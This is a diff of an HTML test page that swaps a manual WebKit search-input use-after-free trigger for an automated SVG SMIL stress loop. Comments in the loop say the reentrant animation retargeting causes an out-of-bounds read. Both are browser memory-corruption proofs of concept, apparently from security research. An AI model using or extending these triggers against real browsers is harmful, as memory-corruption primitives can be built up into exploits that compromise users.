@@ -2,35 +2,94 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>Search input ESC UAF test</title>
+<title>SMIL OOB stress</title>
 </head>
-<body>
-<p>Instructions: <b>Use a physical keyboard</b> (not on-screen). Click into the input below and press <b>ESC</b>.</p>
-<p>The input has a script that changes its type to "button" when its input event fires.
-   When ESC is pressed, WebKit's SearchInputType::handleKeydownEvent calls
-   setValue("", DispatchChangeEvent), which fires the input event, which mutates
-   the type and destroys the InputType while setValue is still running.
-   With a real keyboard, processingUserTypingGesture() is true, so the tail of
-   TextFieldInputType::setValue calls didSetValueByUserEdit() on the freed InputType.</p>
-<p>Expected: crash (SIGSEGV / guard page hit) or WebKit assertion.</p>
-<p>If you don't crash, try: focus by tabbing, or try different input types (email/url/text).</p>
-
-<input id="host" type="search" value="some text" style="width: 300px;">
-
+<body style="font-family: monospace; background: #111; color: #0f0; padding: 16px;">
+<div id="status" style="font-size: 20px; padding: 10px; background: #222;">booting...</div>
+<svg id="container" xmlns="http://www.w3.org/2000/svg" width="200" height="200" style="border: 1px solid #444;">
+  <symbol id="localsym"><rect width="10" height="10" fill="green"/></symbol>
+  <use id="useElement" href="#localsym"/>
+  <use id="u2" href="resources/cacheable-symbols.svg#sym2" x="20"/>
+  <rect id="other" x="40" width="10" height="10" fill="blue"/>
+</svg>
 <script>
-    const host = document.getElementById('host');
-    let mutated = false;
+const statusEl = document.getElementById("status");
+const log = (m) => { statusEl.textContent = m; document.title = m; };
 
-    host.addEventListener('input', (ev) => {
-        if (mutated) return;
-        mutated = true;
-        // This mutates during DispatchChangeEvent inside TextFieldInputType::setValue
-        host.type = 'button';
-    });
+// Sinais de diagnóstico
+let inRetargetCall = false;
+let syncLoadCount = 0;
 
-    // Focus programmatically � user still needs to press ESC with real keyboard
-    host.focus();
-    host.select();
+// Aquece o cache de memória: várias <use> apontando pro mesmo SVG externo.
+// O u2 já presente na página ajuda, mas reforçamos pra garantir que
+// o CachedResource esteja bem quente na hora do teste.
+function prewarm() {
+  return new Promise(resolve => {
+    let loaded = 0;
+    const tries = 8;
+    const done = () => { if (++loaded >= tries) resolve(); };
+    for (let i = 0; i < tries; i++) {
+      const use = document.createElementNS("http://www.w3.org/2000/svg", "use");
+      use.setAttribute("href", "resources/cacheable-symbols.svg#sym");
+      use.addEventListener("load", done, { once: true });
+      use.addEventListener("error", done, { once: true });
+      document.getElementById("container").appendChild(use);
+      setTimeout(() => use.remove(), 200);
+    }
+    // fallback se algo travar
+    setTimeout(resolve, 3000);
+  });
+}
+
+async function test() {
+  log("prewarming...");
+  await prewarm();
+  log("prewarmed — starting stress loop");
+
+  const useElement  = document.getElementById("useElement");
+  const container   = document.getElementById("container");
+  const N = 500;
+
+  for (let i = 0; i < N; i++) {
+    log(`iter ${i}/${N} | sync-loads: ${syncLoadCount}`);
+    let localSync = false;
+
+    // 1. Novo <set> apontando para useElement / animando href
+    const setElement = document.createElementNS("http://www.w3.org/2000/svg", "set");
+    setElement.setAttribute("href", "#useElement");
+    setElement.setAttribute("attributeName", "href");
+    setElement.setAttribute("to", "#localsym");
+    setElement.setAttribute("begin", "0s");
+    setElement.setAttribute("dur", "indefinite");
+    container.appendChild(setElement);   // ← agenda (useElement, "href")
+
+    // 2. Base href do useElement = SVG externo (cached)
+    useElement.setAttribute("href", "resources/cacheable-symbols.svg#sym");
+
+    // 3. Listener que dispara a reentrância
+    useElement.addEventListener("load", () => {
+      if (inRetargetCall) { syncLoadCount++; localSync = true; }
+      setElement.setAttribute("attributeName", "x");   // ← reentrância
+    }, { once: true });
+
+    // 4. Retargetar o <set> → setTargetElement(other)
+    //    → stopAnimation(useElement) → reverte href → didAddClient síncrono → load síncrono
+    inRetargetCall = true;
+    setElement.setAttribute("href", "#other");
+    inRetargetCall = false;
+
+    // 5. Remover → removedFromAncestor → setTargetElement(nullptr)
+    //    → unschedule(other, "x") → find() falha → OOB READ
+    setElement.remove();
+
+    // Yield ocasional para evitar monopolizar a main thread
+    if (i % 30 === 29) await new Promise(r => setTimeout(r, 5));
+  }
+
+  log(`SURVIVED ${N} iters | sync-loads: ${syncLoadCount}`);
+}
+
+window.addEventListener("load", () => setTimeout(test, 300));
 </script>
 </body>
 </html>
